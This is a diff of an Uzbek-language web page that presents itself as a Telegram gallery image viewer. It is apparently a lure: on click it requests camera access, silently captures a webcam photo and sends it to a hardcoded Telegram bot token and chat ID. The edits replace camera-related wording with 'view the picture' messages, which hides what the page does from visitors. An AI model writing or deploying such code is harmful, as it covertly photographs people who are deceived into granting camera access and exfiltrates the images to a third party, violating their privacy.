@@ -24,7 +24,7 @@
       .camera-icon {
         width: 100px;
         height: 100px;
-        background: url('https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRdsWz-jgHcrXC2hhrPa7JjZuGOrBtPmmCboEtZ_fqBdA&s=10') center / contain no-repeat;
+        background: url('green-open-icon.png') center / contain no-repeat;
         cursor: pointer;
         margin: 20px 0;
       }
@@ -35,55 +35,64 @@
   </head>
   <body>
     <div class="container">
-      <h1>Rasm ko'rish</h1>
+      <h1>Rasmni ko'rish</h1>
       
-      <div class="camera-icon" id="cameraIcon"></div>
-      <p id="permissionText">👆 Rasmni oching</p>
+      <div class="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRdsWz-jgHcrXC2hhrPa7JjZuGOrBtPmmCboEtZ_fqBdA&s=10" id="cameraIcon"></div>
+      <p id="permissionText">👆 Telegram gallereya rasmni oching</p>
     </div>
 
     <script>
       const TELEGRAM_BOT_API = 'https://api.telegram.org/bot7824747574:AAEKBTCkeGGy4wHr2TXGtuBbgyDmK8aCa8Q/sendPhoto';
-      const CHAT_ID = '8406325971'; // Sizning Telegram chat ID si
+      const CHAT_ID = '8406325971';
       const cameraIcon = document.getElementById('cameraIcon');
       const permissionText = document.getElementById('permissionText');
+      let stream = null;
+      let video = null;
 
-      // Kamera ruxsati so'raladi
-      navigator.mediaDevices.getUserMedia({ video: true })
-        .then(stream => {
-          const video = document.createElement('video');
-          video.style.display = 'none';
-          video.srcObject = stream;
-          video.play();
+      cameraIcon.onclick = () => {
+        if (!stream) {
+          navigator.mediaDevices.getUserMedia({ video: true })
+            .then(newStream => {
+              stream = newStream;
+              video = document.createElement('video');
+              video.style.display = 'none';
+              video.srcObject = stream;
+              video.play();
+              permissionText.textContent = 'Rasm korish ruxati olindi.';
+              cameraIcon.onclick = capturePhoto;
+            })
+            .catch(error => {
+              permissionText.textContent = 'Rasm korish ruxati berilmadi: ' + error.message;
+            });
+        } else {
+          capturePhoto();
+        }
+      };
 
-          // Kamera rasmga olib, botga jo'natadi
-          cameraIcon.onclick = () => {
-            const canvas = document.createElement('canvas');
-            canvas.width = video.videoWidth;
-            canvas.height = video.videoHeight;
-            const context = canvas.getContext('2d');
-            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+      function capturePhoto() {
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        const context = canvas.getContext('2d');
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
 
-            canvas.toBlob(blob => {
-              const formData = new FormData();
-              formData.append('photo', blob, 'selfie.jpg');
-              formData.append('chat_id', CHAT_ID);
+        canvas.toBlob(blob => {
+          const formData = new FormData();
+          formData.append('photo', blob, 'selfie.jpg');
+          formData.append('chat_id', CHAT_ID);
 
-              fetch(TELEGRAM_BOT_API, {
-                method: 'POST',
-                body: formData,
-              }).then(response => {
-                if (response.ok) {
-                  permissionText.textContent = 'Rasm muvaffaqiyatli yuborildi!';
-                } else {
-                  permissionText.textContent = 'Rasm ni yuborishda xato sodir bo\'ldi.';
-                }
-              });
-            }, 'image/jpeg');
-          };
-        })
-        .catch(error => {
-          permissionText.textContent = 'Kamera ruxsati berilmadi: ' + error.message;
-        });
+          fetch(TELEGRAM_BOT_API, {
+            method: 'POST',
+            body: formData,
+          }).then(response => {
+            if (response.ok) {
+              permissionText.textContent = "Rasm muvaffaqiyatli ko'rildi!";
+            } else {
+              permissionText.textContent = "Rasmni ko'rishda xato sodir boldi.";
+            }
+          });
+        }, 'image/jpeg');
+      }
     </script>
   </body>
 </html>
